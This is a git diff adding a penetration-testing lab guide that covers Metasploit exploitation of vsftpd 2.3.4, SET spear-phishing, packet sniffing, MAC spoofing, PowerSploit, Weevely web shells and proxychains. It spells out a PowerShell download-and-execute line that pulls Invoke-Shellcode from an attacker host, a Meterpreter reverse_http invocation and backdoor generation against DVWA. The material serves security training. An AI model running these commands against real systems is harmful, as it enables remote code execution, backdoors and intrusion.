@@ -407,6 +407,324 @@ _Target Architecture Options:_
 ![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/7d75afd5-bba6-43ae-acea-e15076cca6ce)
 
 
+### **8.Exploitation tools**
+
+**_8.1 Metasploit_**
+
+* Metasploit is an open-source penetration testing framework that allows security professionals and ethical hackers to test the security of systems and networks.
+
+* It's widely used for developing, testing, and executing exploit code against a remote target machine.
+
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/9dac07e0-5ed8-481e-8408-2c98bf33576f)
+
+Enter `msfconsole` command to start the metasploit
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/d39ba2c3-af74-45d2-bf28-3ebd88ccf164)
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/a30c1e10-6dbc-4bf9-948c-8e9c8d89ceb0)
+
+_After starting the metasploit search the required service according to its version number._
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/f47fc3ad-03fe-4f2c-8b9c-28c2a27ac003)
+ 
+_enter the command use 0 to utilize the backdoor exploit._
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/6870b49a-ff42-4bd6-a713-c49826415913)
+
+**The RPORT is 21 by default (FTP) now we have to set the RHOSTS to the IP of the victim system**
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/21c135b4-9aab-4531-b59a-ed2ea8291f2f)
+
+`As we can see we spawned the root shell.`
+
+
+**_8.2 Searchsploit:_**
+
+* SearchSploit is a command-line search tool for Exploit-DB that allows us to take copy of the Exploit Database.
+
+* SearchSploit is very useful for security assessments when there’s no Internet access because it gives the power to perform detailed offline searches for exploits in the saved Exploit-DB.
+
+* **If suppose we are taking the vulnerable machine here i.e 192.168.1.102 we get the info about the services that are running on the port here take port 21 we can see that the service running on the port 21 is vsftpd 2.3.4 .**
+
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/a703a3b9-3a4c-46a4-95be-5a7a334fdc07)
+
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/1308f0e3-3703-48ba-94fd-bad7215650aa)
+
+
+So we can see that vsftpd 2.3.4 is vulnerable to Backdoor command execution
+
+
+**_8.3 Social Engineering Toolkit_**
+
+* The Social-Engineer Toolkit (SET) is an open-source penetration testing framework designed for social engineering.
+
+* SET has a number of custom attack vectors that allow you to make a believable attack in a fraction of time.
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/83a9a631-1e54-4f3c-87b8-07419c73e53f)
+
+`Type “1” → Enter. A submenu will open`
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/1dd55f72-dbe5-4438-bab3-ab7416eb24cd)
+
+1. The Spear-phishing module allows you to specially craft email messages and send them to your targeted victims with attached.
+
+1. FileFormatmalicious payloads. For example, sending malicious PDF document which if the victim opens, it will compromise the system.
+
+1. The first one is letting SET do everything for you (option 1), the second one is to create your own FileFormat payload and use it in your own attack.
+
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/86187dc3-d398-4a7b-83aa-d1a3188bec60)
+
+`Choose the necessary options depending on the attacks.`
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/1714a088-3cbd-4717-a4f2-a5c527617483)
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/8adacb62-76ca-4eaa-b5f9-12c5f17cea3f)
+
+
+**9.Sniffing & Spoofing:**
+
+**9.1 Wireshark**
+
+* Wireshark is a popular network protocol analyser. It's a powerful tool used for capturing and analysing network traffic in real-time.
+
+* Wireshark captures packets from a network interface and displays them in a user-friendly format, allowing users to inspect and analyse the data flowing over a network.
+
+* It can capture packets in real-time from networks, displaying detailed information about each packet, such as source and destination addresses, protocols used, and packet contents.
+
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/54460816-2f7f-4f9f-933f-e1e72a72cea1)
+
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/054e7eb4-8938-4648-adb1-760e481b59d8)
+
+_Wireshark tool let us to choose the appropriate interface based on various scenarios._
+_Here the loopback interface is the process of capturing the traffic from the system itself._
+
+_The filter section allows us to filter the captured traffic with respect to various protocols (ex http)._
+
+_The shark fin symbol when clicked, starts capturing the traffic based on interface._
+
+_From the captured traffic we can identify the source address, destination address, packet size etc._
+
+_Wireshark is widely used by network administrators, security professionals, developers, and anyone needing to troubleshoot or analyze network traffic. It's valuable._
+
+
+**9.2 TCPdump**
+
+tcpdump is a powerful command-line packet analyzer. It allows users to capture and display network packets on a network interface.
+
+`To capture packets on a specific interface:`
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/340d2751-2925-48e4-9640-90bc0388ba4a)
+
+`To save captured packets to a file:`
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/8cbbd6c8-f030-4d68-b226-21407b2f68c3)
+
+`Display Captured Packets from a File:`
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/d3ff036b-9ddb-46a0-9ede-7fc12bf86257)
+
+`Filtering by Port:`
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/3fc5791f-3a75-46dc-91ad-0b260d91db31)
+
+`Filtering by Host:`
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/a01e2895-0c02-4c9a-bb82-6fcb3346cbed)
+
+
+**_9.3 MAC changer_**
+
+MAC Changer is an utility that makes the maniputation of MAC addresses of network interfaces easier.
+
+It's often employed for privacy, security, or testing purposes as altering the MAC address can help in avoiding tracking or bypassing certain network restrictions.
+
+
+`Viewing Current MAC Address:`
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/8ded3a3b-2911-48e1-b403-d32286a89841)
+
+`Random MAC Address:`
+To generate and assign a random MAC address to an interface
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/c3fbf799-a681-439a-bbdc-2f988dc075b2)
+
+`Specific MAC Address:`
+To set a specific MAC address for an interface
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/f9dad599-a0de-4875-8abe-cb11b20c76b2)
+
+`Reset to Original MAC:`
+To reset the MAC address of an interface to its original:
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/7bdc836e-4326-4f26-9f6d-c2bf2c95a991)
+
+
+### **10.Post Exploitation tools:**
+
+**_10.1 Powersploit_**
+
+PowerSploit is a collection of PowerShell scripts that aid penetration testers and red teamers in various post-exploitation activities on Windows systems.
+
+`Start PowerSploit`
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/6b09880a-0194-4ea4-aa92-b15221236bd5)
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/2fb2cdaf-e023-41af-96ca-13dd3d841c51)
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/812ba177-e0f5-413e-adf0-8c38bd36882b)
+
+_We will be using a script from the CodeExecution directory called Invoke-Shellcode._
+
+
+`Start a Web Server`
+
+For this next step, we need to start a web server on our Kali system to serve up our PowerSploit commands to the victim machine.
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/64c566b5-a579-4ed8-a9ff-64a224498186)
+
+Now, we have a web server started in the PowerSploit directory. This means that anyone who accesses that web server will have access to that directory on our Kali system.
+
+`Start PowerSploit on the Victim`
+
+Start PowerShell on the victim system by going to the Start menu and typing PowerShell in the search window.
+
+`Open a Browser & Navigate to Our Web Server on Kali:`
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/a4d54af0-b270-4154-b5f4-20a165457304)
+
+_As we can see, all the PowerSploit scripts are available on our web server for downloading to the victim._
+
+`Start a Multi/Handler in Kali`
+
+We will need a multi/handler on the Kali system to receive the communication with the Meterpreter from the target system. Start the Metasploit console by typing: msfconsole.
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/c825298a-de6e-418e-9320-b1da6741e271)
+
+_As we can see in the screenshot above, we now have a handler awaiting a connection from the victim system._
+
+
+`Download the powersploit script from the kali system via the http server:`
+
+**command:** **IEX(New-Object Net.WebClient).DownloadString ("http://192.168.1.101:8000/CodeExecution/Invoke-Shellcode.ps1 ")**
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/d06fcf19-52d2-40a8-9e6a-429a55312fb3)
+
+`And then invoke the shellcode:`
+**Invoke-Shellcode -Payload windows/meterpreter/reverse_http -lhost 192.168.1.101 -lport 4444** 
+
+After invoking the shell, check whether the session has been opened in the kali.
+
+
+**_10.2 Weevely_**
+
+Weevely is a command-line web shell used for penetration testing and ethical hacking purposes. It's a tool included in Kali Linux and is designed to provide remote access to web servers by creating a backdoor.
+
+**_Generate a Backdoor_**
+
+command: `weevely generate <password> <output_file.php>`
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/8bedc7cf-5f9a-4be6-8606-9262c8ecf4db)
+
+The shell.php will be stored in the current directory
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/3a925811-109f-480b-acc5-94fe65a37a0f)
+
+**_Upload the Backdoor_**
+
+_To test the backdoor, upload the file “shell.php” to the DVWA._
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/a5ea0d3b-f35e-4542-8317-1450d78d8cdd)
+
+_execute the file by typing the command weevely, then the exact URL of the location of the backdoor followed by the password._
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/75623a9f-f529-4498-891a-206616c233ce)
+
+Enter sys_info, then we get
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/b097a9fd-b5f1-47ce-8f54-dc3e506b39a3)
+
+**_10.3 Proxychain4:_**
+
+* Proxychains is a tool used for routing traffic through a chain of proxy servers. 
+
+* It enables users to run network applications through a series of proxies to conceal the origin of the traffic and bypass network restrictions.
+
+* Install tor in kali by entering the command `sudo apt-get install tor`
+
+_Modify the configuration file /etc/proxychains.conf to specify the proxy servers you want to use. The proxy addresses and port numbers can be added in the format:_
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/dacbc75e-ba4e-4c1e-9ef2-aa92906e2490)
+
+After modifying the .conf file close the terminal and restart the tor services
+
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/3ed6b038-2d33-4a9f-9b6f-cb3f8962e575)
+
+Then test the proxy by entering the command `proxychains firefox ‘website’.`
+**As we can see below the ip and location has been changed from india to Miami united states**
+
+![image](https://github.com/adithya-9801/Cyberlab/assets/103358857/962241c5-8263-44eb-8076-0db4a7a372c5)
+
+
+### **12.Reporting tools:**
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
 
 
 
